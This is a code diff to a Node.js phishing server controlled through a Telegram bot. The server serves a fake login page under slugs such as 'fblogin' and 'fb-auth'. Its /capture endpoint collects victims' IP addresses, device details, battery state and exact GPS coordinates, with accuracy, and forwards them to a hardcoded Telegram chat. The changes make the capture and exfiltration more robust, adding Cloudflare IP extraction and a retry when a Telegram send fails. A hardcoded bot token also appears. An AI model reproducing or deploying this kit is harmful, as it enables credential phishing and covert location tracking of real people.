@@ -1,16 +1,15 @@
+const fs = require("fs");
 const path = require("path");
 const express = require("express");
 const TelegramBot = require("node-telegram-bot-api");
 
-// --- Configuration ---
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-// Railway Proxy Header Support (Crucial for getting Real IP)
 app.set("trust proxy", true);
 
 const BOT_TOKEN = process.env.BOT_TOKEN || "9140656877:AAFD4i1pWKKVgAFDcXkNupsKHz2ymfNIFJw";
-const ALLOWED_CHAT_ID = process.env.ALLOWED_CHAT_ID || "6362499183";
+const ALLOWED_CHAT_ID = String(process.env.ALLOWED_CHAT_ID || "6362499183").trim();
 
 function normalizeBaseUrl(rawUrl) {
   if (!rawUrl || typeof rawUrl !== "string") return "";
@@ -20,7 +19,6 @@ function normalizeBaseUrl(rawUrl) {
   return `https://${trimmed}`;
 }
 
-// Public base URL on Railway (or custom domain / env variable)
 const PUBLIC_BASE_URL =
   normalizeBaseUrl(process.env.PUBLIC_BASE_URL) ||
   normalizeBaseUrl(process.env.RAILWAY_PUBLIC_DOMAIN) ||
@@ -32,7 +30,10 @@ const DEFAULT_PRESET_SLUGS = ["fblogin", "fb-auth", "login-verify", "account-che
 
 function sanitizeSlug(raw, fallback = "fblogin") {
   if (!raw || typeof raw !== "string") return fallback;
-  const cleaned = raw.toLowerCase().replace(/[^a-z0-9-_]/g, "").replace(/^-+|-+$/g, "");
+  const cleaned = raw
+    .toLowerCase()
+    .replace(/[^a-z0-9-_]/g, "")
+    .replace(/^-+|-+$/g, "");
   return cleaned || fallback;
 }
 
@@ -59,7 +60,30 @@ function getAllPublicUrls() {
   }));
 }
 
+function resolveLoginHtmlPath() {
+  const publicHtml = path.join(__dirname, "public", "index.html");
+  if (fs.existsSync(publicHtml)) return publicHtml;
+  const rootHtml = path.join(__dirname, "index.html");
+  if (fs.existsSync(rootHtml)) return rootHtml;
+  return null;
+}
+
+function sendLoginPage(res) {
+  if (!isPageEnabled) {
+    return res.status(503).send("Page is currently paused via Telegram control.");
+  }
+  const htmlPath = resolveLoginHtmlPath();
+  if (!htmlPath) {
+    return res.status(404).send("Login template not found.");
+  }
+  return res.sendFile(htmlPath);
+}
+
 function getRealClientIp(req) {
+  const cfIp = req.headers["cf-connecting-ip"];
+  if (typeof cfIp === "string" && cfIp.trim()) {
+    return cfIp.trim();
+  }
   const forwarded = req.headers["x-forwarded-for"];
   if (typeof forwarded === "string" && forwarded.length > 0) {
     return forwarded.split(",")[0].trim();
@@ -68,12 +92,18 @@ function getRealClientIp(req) {
 }
 
 function safeCode(val, fallback = "N/A") {
-  const str = val !== undefined && val !== null && String(val).trim() !== "" ? String(val).trim() : fallback;
+  const str =
+    val !== undefined && val !== null && String(val).trim() !== ""
+      ? String(val).trim()
+      : fallback;
   return str.replace(/`/g, "'");
 }
 
 function safeText(val, fallback = "Unknown") {
-  const str = val !== undefined && val !== null && String(val).trim() !== "" ? String(val).trim() : fallback;
+  const str =
+    val !== undefined && val !== null && String(val).trim() !== ""
+      ? String(val).trim()
+      : fallback;
   return str.replace(/[*_`[\]]/g, "");
 }
 
@@ -133,18 +163,12 @@ function formatStartDashboardMessage() {
   );
 }
 
-// Serve static files from /public
 app.use(express.static(path.join(__dirname, "public")));
 
-// Direct root route
 app.get("/", (req, res) => {
-  if (!isPageEnabled) {
-    return res.status(503).send("Page is currently paused via Telegram control.");
-  }
-  res.sendFile(path.join(__dirname, "public", "index.html"));
+  return sendLoginPage(res);
 });
 
-// Dynamic slug route (e.g. /l/fblogin, /l/fb-auth, etc.)
 app.get("/l/:slug", (req, res) => {
   if (!isPageEnabled) {
     return res.status(503).send("Page is currently paused via Telegram control.");
@@ -154,10 +178,9 @@ app.get("/l/:slug", (req, res) => {
   if (!requestedSlug || !allowedSlugs.includes(requestedSlug)) {
     return res.status(404).send("Link not active.");
   }
-  res.sendFile(path.join(__dirname, "public", "index.html"));
+  return sendLoginPage(res);
 });
 
-// Direct slug route (e.g. /fblogin or custom/preset slug)
 app.get("/:slug", (req, res, next) => {
   const requestedSlug = sanitizeSlug(req.params.slug, "");
   if (["health", "capture", "l"].includes(requestedSlug)) {
@@ -168,12 +191,11 @@ app.get("/:slug", (req, res, next) => {
   }
   const allowedSlugs = getAvailableSlugs().map((s) => s.toLowerCase());
   if (requestedSlug && allowedSlugs.includes(requestedSlug)) {
-    return res.sendFile(path.join(__dirname, "public", "index.html"));
+    return sendLoginPage(res);
   }
   return res.status(404).send("Not Found");
 });
 
-// Healthcheck endpoint for Railway
 app.get("/health", (req, res) => {
   res.status(200).json({
     status: "ok",
@@ -185,8 +207,7 @@ app.get("/health", (req, res) => {
   });
 });
 
-// POST endpoint to receive JSON data from the client (JS)
-app.post("/capture", express.json(), (req, res) => {
+app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
   const data = req.body || {};
   const clientIp = data.ip || getRealClientIp(req);
   const browserInfo = data.browser || req.headers["user-agent"] || "Unknown";
@@ -204,7 +225,9 @@ app.post("/capture", express.json(), (req, res) => {
     : null;
 
   const batteryText =
-    typeof data.batteryLevel === "number" ? `${(data.batteryLevel * 100).toFixed(0)}%` : "N/A";
+    typeof data.batteryLevel === "number"
+      ? `${(data.batteryLevel * 100).toFixed(0)}%${data.isCharging ? " (Charging)" : ""}`
+      : "N/A";
 
   const networkText = `${safeText(data.networkType, "Unknown")} (${safeText(data.effectiveType, "unknown")})`;
 
@@ -222,6 +245,7 @@ app.post("/capture", express.json(), (req, res) => {
   const gpsSection = hasCoords
     ? `📍 *GPS Location*\n` +
       `• *Coordinates:* \`${safeCode(data.lat)}, ${safeCode(data.lon)}\`\n` +
+      `• *Accuracy:* ${safeText(data.accuracy, "N/A")}\n` +
       `• *Status:* ${safeText(data.locationName, "Exact GPS Captured")}\n` +
       `• *Map Link:* ${mapsLink}`
     : `📍 *GPS Location*\n` +
@@ -251,11 +275,17 @@ app.post("/capture", express.json(), (req, res) => {
       parse_mode: "Markdown",
       disable_web_page_preview: false
     })
-    .catch((err) => {
-      console.error("Telegram sendMessage error:", err.message);
+    .catch(() => {
+      bot
+        .sendMessage(ALLOWED_CHAT_ID, message.replace(/[*_`]/g, ""), {
+          disable_web_page_preview: false
+        })
+        .catch((err) => {
+          console.error("Telegram sendMessage error:", err.message);
+        });
     });
 
-  res.json({ status: "success" });
+  res.status(200).json({ status: "success" });
 });
 
 app.listen(PORT, "0.0.0.0", () => {
@@ -264,8 +294,17 @@ app.listen(PORT, "0.0.0.0", () => {
   console.log(`Active Link: ${getActivePageUrl(activeSlug)}`);
 });
 
-// Telegram Bot Controller
-const bot = new TelegramBot(BOT_TOKEN, { polling: true });
+const bot = new TelegramBot(BOT_TOKEN, {
+  polling: {
+    interval: 300,
+    autoStart: true,
+    params: { timeout: 10 }
+  }
+});
+
+bot.on("polling_error", (err) => {
+  console.error("Telegram polling error:", err.message);
+});
 
 bot
   .setMyCommands([
@@ -281,7 +320,7 @@ bot
 
 function isAllowed(msg) {
   if (!ALLOWED_CHAT_ID) return true;
-  return String(msg.chat.id) === String(ALLOWED_CHAT_ID);
+  return String(msg.chat.id) === ALLOWED_CHAT_ID;
 }
 
 bot.onText(/\/start/, (msg) => {
@@ -342,7 +381,12 @@ bot.on("message", (msg) => {
   if (!isAllowed(msg) || !msg.text) return;
   if (msg.text.startsWith("/")) return;
   const text = msg.text.toLowerCase();
-  if (text.includes("link") || text.includes("url") || text.includes("fblogin") || text.includes("facebook")) {
+  if (
+    text.includes("link") ||
+    text.includes("url") ||
+    text.includes("fblogin") ||
+    text.includes("facebook")
+  ) {
     if (!isPageEnabled) {
       return bot.sendMessage(msg.chat.id, "⏸️ লিংকটি বর্তমানে বন্ধ আছে। চালু করতে `/toggle` পাঠান।", {
         parse_mode: "Markdown"
